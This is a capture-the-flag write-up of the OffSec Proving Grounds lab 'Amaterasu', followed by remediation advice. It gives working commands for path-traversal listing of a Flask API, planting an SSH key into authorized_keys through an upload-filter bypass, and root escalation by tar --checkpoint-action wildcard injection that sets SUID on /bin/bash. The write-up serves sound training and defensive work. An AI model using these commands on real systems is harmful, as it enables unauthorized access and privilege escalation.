@@ -1,0 +1,311 @@
+---
+title: "Amaterasu"
+platform: "OffSec Proving Grounds"
+date: 2026-08-28
+difficulty: Easy
+category: ["web", "linux", "privesc"]
+tags: ["path-traversal", "flask-api", "file-upload-bypass", "ssh-key", "tar-wildcard", "suid"]
+status: Completed
+summary: "Flask REST API on Fedora — path traversal through /file-list exposes a user's SSH key, extension-filter bypass writes to authorized_keys, and root escalation uses tar wildcard injection in a root cron job."
+lab_only: true
+os: Linux
+tools: ["nmap", "ffuf", "curl", "ssh-keygen", "ssh"]
+---
+
+import Callout from '../../../components/Callout.astro';
+
+<Callout type="note" title="Lab only">
+This exercise was performed in an authorized lab environment on OffSec Proving
+Grounds. The contents of `local.txt` and `proof.txt` are deliberately redacted
+in screenshots because OffSec policy prohibits their publication.
+</Callout>
+
+## Context & scope
+
+Target machine: **Amaterasu** on OffSec Proving Grounds. A Linux (Fedora) box
+running a small custom Flask REST API that provides the initial attack surface.
+
+- Target: `192.168.71.249`
+- Attacker: `192.168.49.71` (Kali through OffSec OpenVPN)
+
+## Reconnaissance
+
+### Ports & services
+
+```bash
+nmap 192.168.71.249 -sC -sV -p- -Pn --open
+```
+
+<figure>
+  <img src="/images/amaterasu/1.png" alt="nmap reveals anonymous FTP, SSH, a Werkzeug API and Apache" />
+  <figcaption>Four services: anonymous FTP (21), SSH on a non-standard port (25022), a Python/Werkzeug API (33414), and Fedora Apache (40080).</figcaption>
+</figure>
+
+Immediately interesting points:
+
+- **Anonymous FTP** — worth checking for file uploads, but the listing timed out here, so it was probably empty or restricted.
+- **SSH 25022** — a non-standard port worth remembering for later, probably using key-based authentication.
+- **Werkzeug 2.2.3 / Python 3.9.13** on 33414 indicates **Flask**. A custom API is often the most promising attack surface.
+- **Apache 40080** displays “My test page” and is probably a decoy.
+
+I decided to focus on the Flask API.
+
+### API enumeration
+
+<figure>
+  <img src="/images/amaterasu/2.png" alt="ffuf on port 33414 discovers /help and /info" />
+  <figcaption>ffuf with common.txt finds two endpoints returning 200: <code>/help</code> and <code>/info</code>.</figcaption>
+</figure>
+
+```bash
+ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+     -u http://192.168.71.249:33414/FUZZ
+```
+
+`/help` is explicit: the developer left a complete list of endpoints.
+
+<figure>
+  <img src="/images/amaterasu/3.png" alt="GET /help returns JSON listing the API endpoints" />
+  <figcaption>The API documents itself: <code>/info</code>, <code>/help</code>, <code>/file-list?dir=/tmp</code> and <code>/file-upload</code>. Two obvious primitives: <b>listing</b> and <b>uploading</b> files.</figcaption>
+</figure>
+
+## Initial access
+
+### Path traversal through /file-list
+
+The `dir` parameter is passed directly to the filesystem call without sanitization.
+I moved up the directory tree and enumerated it methodically:
+
+<figure>
+  <img src="/images/amaterasu/4.png" alt="curl on /file-list exposes /home/alfredo/.ssh containing id_rsa" />
+  <figcaption>Three successive curl requests: <code>/home</code> reveals one user, <b>alfredo</b>; their home contains <code>.ssh</code> and <code>restapi</code>; <code>.ssh</code> contains <b>id_rsa</b> and <b>id_rsa.pub</b>.</figcaption>
+</figure>
+
+```bash
+curl -G http://192.168.71.249:33414/file-list --data-urlencode 'dir=/home'
+# ["alfredo"]
+curl -G http://192.168.71.249:33414/file-list --data-urlencode 'dir=/home/alfredo'
+# [".bash_logout",".bash_profile",".bashrc","local.txt",".ssh","restapi",".bash_history"]
+curl -G http://192.168.71.249:33414/file-list --data-urlencode 'dir=/home/alfredo/.ssh'
+# ["id_rsa","id_rsa.pub"]
+```
+
+Two options at this stage:
+
+1. **Read `id_rsa`** through a file-read primitive, which the API does not expose — a dead end.
+2. **Write to `authorized_keys`** through `/file-upload`, which accepts an arbitrary `filename` — promising.
+
+### Generating a key pair
+
+<figure>
+  <img src="/images/amaterasu/5.png" alt="Local ssh-keygen generates an ed25519 my_key / my_key.pub pair" />
+  <figcaption>A local <code>ed25519</code> pair with an empty passphrase for straightforward scripting.</figcaption>
+</figure>
+
+```bash
+ssh-keygen -f my_key -N ""
+```
+
+### Bypassing the extension filter
+
+The `/file-upload` endpoint has two safeguards:
+
+1. It requires a `filename` field — the destination name on the server.
+2. It filters allowed extensions: `txt, pdf, png, jpg, jpeg, gif`.
+
+<figure>
+  <img src="/images/amaterasu/6.png" alt="Two rejected upload attempts: without filename, then with my_key.pub" />
+  <figcaption>First rejection: no <code>filename</code>. Second rejection: <b>my_key.pub</b>, because <code>.pub</code> is outside the whitelist. The filter checks the <b>uploaded</b> filename, not the <code>filename</code> value.</figcaption>
+</figure>
+
+The flaw is that it checks the **extension of the uploaded file** (`file=@…`), not the `filename` field used as the destination. A local rename is enough:
+
+<figure>
+  <img src="/images/amaterasu/7.png" alt="mv my_key.pub my_key.txt — renaming to bypass the filter" />
+  <figcaption>On the attacker side: <code>my_key.pub</code> → <code>my_key.txt</code>. The extension passes the whitelist while the OpenSSH public key contents remain identical.</figcaption>
+</figure>
+
+### Writing authorized_keys
+
+<figure>
+  <img src="/images/amaterasu/9.png" alt="curl POST /file-upload with filename=/home/alfredo/.ssh/authorized_keys — File successfully uploaded" />
+  <figcaption>Upload accepted: <code>filename</code> points to <code>authorized_keys</code>, where the contents of <code>my_key.txt</code> are written unchanged. The service apparently runs with alfredo's permissions; otherwise it could not write to this <code>.ssh</code> directory.</figcaption>
+</figure>
+
+```bash
+curl -X POST http://192.168.71.249:33414/file-upload \
+     -F 'file=@my_key.txt' \
+     -F 'filename=/home/alfredo/.ssh/authorized_keys'
+# {"message":"File successfully uploaded"}
+```
+
+Verify that the file appeared:
+
+<figure>
+  <img src="/images/amaterasu/10.png" alt="/file-list on .ssh now shows authorized_keys" />
+  <figcaption>Confirmation: <code>authorized_keys</code> is now present alongside <code>id_rsa</code> and <code>id_rsa.pub</code>.</figcaption>
+</figure>
+
+### SSH with the planted key
+
+<figure>
+  <img src="/images/amaterasu/11.png" alt="ssh -i my_key alfredo@192.168.71.249 -p25022 — session opened as alfredo" />
+  <figcaption>SSH session opened: <code>[alfredo@fedora ~]$</code>.</figcaption>
+</figure>
+
+```bash
+ssh -i my_key alfredo@192.168.71.249 -p 25022
+# [alfredo@fedora ~]$
+```
+
+<figure>
+  <img src="/images/amaterasu/12.png" alt="ls in alfredo's home — redacted local.txt and restapi" />
+  <figcaption>Alfredo's home contains <code>local.txt</code> (redacted under OffSec policy) and the <code>restapi</code> directory hosting the Flask service.</figcaption>
+</figure>
+
+<Callout type="finding" title="Initial access vector">
+Path traversal in `/file-list?dir=...` reveals a user named `alfredo`. The
+extension filter in `/file-upload` checks the uploaded filename rather than
+the destination, and the service runs with `alfredo`'s permissions. Renaming
+the public key to `.txt` and writing it to `~/.ssh/authorized_keys` provides
+direct SSH access.
+</Callout>
+
+## Privilege escalation — tar wildcard injection
+
+### Discovering the root cron job
+
+<figure>
+  <img src="/images/amaterasu/13.png" alt="cat /etc/crontab shows a root job every minute running backup-flask.sh with tar czf * in /home/alfredo/restapi" />
+  <figcaption>A root cron job <code>{'*/1 * * * *'}</code> executes <code>/usr/local/bin/backup-flask.sh</code>. The script runs <code>{'tar czf /tmp/flask.tar.gz *'}</code> inside a directory <b>I control</b> (<code>/home/alfredo/restapi</code>). An unquoted <code>{'*'}</code> pattern plus tar means option injection.</figcaption>
+</figure>
+
+Script contents:
+
+```bash
+#!/bin/sh
+export PATH="/home/alfredo/restapi:$PATH"
+cd /home/alfredo/restapi
+tar czf /tmp/flask.tar.gz *
+```
+
+The shell expands the `*` glob **before** passing it to tar. If I create files
+whose names start with `--`, tar interprets them as options. Two useful options
+are `--checkpoint` for periodic triggers and `--checkpoint-action=exec=CMD`
+for the command to execute at each trigger. Together, they turn tar into a
+command executor.
+
+### Crafting the payload
+
+<figure>
+  <img src="/images/amaterasu/14.png" alt="Create shell.sh (chmod +s /bin/bash), then touch the --checkpoint files" />
+  <figcaption>Three elements: <code>shell.sh</code> containing the payload (<code>chmod +s /bin/bash</code>), then two flag files, <code>--checkpoint=1</code> and <code>--checkpoint-action=exec=sh shell.sh</code>, created with <code>touch --</code>. The <code>--</code> prevents touch itself from interpreting the options.</figcaption>
+</figure>
+
+```bash
+cd ~/restapi
+echo 'chmod +s /bin/bash' > shell.sh
+chmod +x shell.sh
+touch -- "--checkpoint=1"
+touch -- "--checkpoint-action=exec=sh shell.sh"
+```
+
+After the cron job triggers, within at most 60 seconds, expanding `*` gives tar
+approximately this command:
+
+```
+tar czf /tmp/flask.tar.gz --checkpoint=1 --checkpoint-action=exec=sh\ shell.sh app.py main.py __pycache__ shell.sh
+```
+
+Tar then executes `sh shell.sh` **as root**, setting the SUID bit on `/bin/bash`.
+
+### Verifying SUID
+
+<figure>
+  <img src="/images/amaterasu/15.png" alt="ls -la /bin/bash — rwsr-sr-x permissions confirm the SUID bit set by cron" />
+  <figcaption><code>-rwsr-sr-x</code> — the <code>s</code> instead of the owner's <code>x</code> confirms SUID is active. Cron successfully executed <code>shell.sh</code> as root.</figcaption>
+</figure>
+
+### The `-p` trap
+
+<figure>
+  <img src="/images/amaterasu/16.png" alt="Running /bin/bash directly drops privileges: the prompt remains $ (alfredo)" />
+  <figcaption>A classic trap: without <code>-p</code>, bash <b>resets EUID to the real UID</b> at startup, leaving an alfredo shell despite SUID.</figcaption>
+</figure>
+
+<figure>
+  <img src="/images/amaterasu/17.png" alt="/bin/bash -p opens a root shell, ls /root lists proof.txt" />
+  <figcaption>With <code>-p</code>, bash retains the root EUID. The prompt is <code>#</code>, and <code>ls /root</code> lists <code>proof.txt</code>.</figcaption>
+</figure>
+
+```bash
+/bin/bash -p
+# bash-5.1# id
+# uid=1000(alfredo) gid=1000(alfredo) euid=0(root) egid=0(root)
+```
+
+### Proof
+
+<figure>
+  <img src="/images/amaterasu/flag_root.png" alt="cat /root/proof.txt returns the redacted hash" />
+  <figcaption>The contents of <code>/root/proof.txt</code> are redacted under OffSec policy.</figcaption>
+</figure>
+
+<Callout type="finding" title="Complete chain">
+1. `nmap` → Flask API on port 33414.
+2. `/help` → self-documented endpoints (`/file-list`, `/file-upload`).
+3. Path traversal `/file-list?dir=/home/alfredo/.ssh` → `id_rsa` and `id_rsa.pub` discovered.
+4. Generate a local key pair and rename `.pub` to `.txt` to bypass the extension filter.
+5. Upload to `~/.ssh/authorized_keys` through `/file-upload`.
+6. SSH as `alfredo@…` on port 25022 with the planted key.
+7. Root cron running `tar czf *` in a writable directory → wildcard injection with `--checkpoint` and `--checkpoint-action`.
+8. Payload sets SUID on `/bin/bash` → `/bin/bash -p` → **root**.
+</Callout>
+
+## Remediation
+
+### Flask API
+
+- **Sanitize every filesystem parameter** — never call `open(request.args['dir'])` directly. Use a strict path whitelist, resolve paths with `os.path.realpath()`, and verify that the result remains under an authorized root.
+- **Reject absolute paths in `filename`** with `os.path.isabs()` and forbid every occurrence of `..`. The destination must be **calculated** by the API, not supplied by the client.
+- **Do not rely on extension filtering** — it proves nothing about file contents. If filtering is required, validate with `python-magic` or the uploaded file's binary header.
+- **Run the service under a dedicated user** such as `flaskuser`, with no home directory or shell, rather than a real user account that has a `.ssh/` directory.
+- **Do not expose `/help` in production** — self-documentation gives the attacker valuable information.
+
+### Operating system
+
+- **Avoid `tar *` patterns in root cron jobs** when the target directory is
+  writable by a non-root user. Two possible fixes:
+
+  ```bash
+  # Option 1: delimit filenames and prevent option interpretation
+  cd /home/alfredo/restapi
+  tar czf /tmp/flask.tar.gz -- *
+
+  # Option 2: do not enter the directory
+  tar czf /tmp/flask.tar.gz -C /home/alfredo restapi
+  ```
+
+- **Least privilege:** this backup does not need root. Create a dedicated
+  `backup` account that owns the destination directory.
+- **Audit SUID binaries regularly:** add `find / -perm -4000 -type f 2>/dev/null`
+  to inventory checks and alert if `/bin/bash` appears.
+
+## Key takeaways
+
+- A `/help` endpoint that **documents the API itself** is a reliable source of
+  offensive information. Always test it before any brute-force enumeration.
+- An upload filter that checks the **uploaded file extension** while the
+  **destination** is client-controlled is inherently bypassable: what matters
+  is what gets written to disk, not what was received.
+- **Tar wildcard injection** through `--checkpoint` and `--checkpoint-action`
+  is the canonical primitive when `tar czf … *` appears in a cron job using a
+  writable directory. Adding `--` before `*` breaks the attack.
+- The bash/dash `-p` flag again proved essential, just as on ColddBox. After
+  encountering it twice, it is hard to forget.
+- Planting an SSH key in `authorized_keys` remains **one of the most reliable
+  initial-access vectors** whenever arbitrary file writing is possible in a
+  user's context.
+
+
+
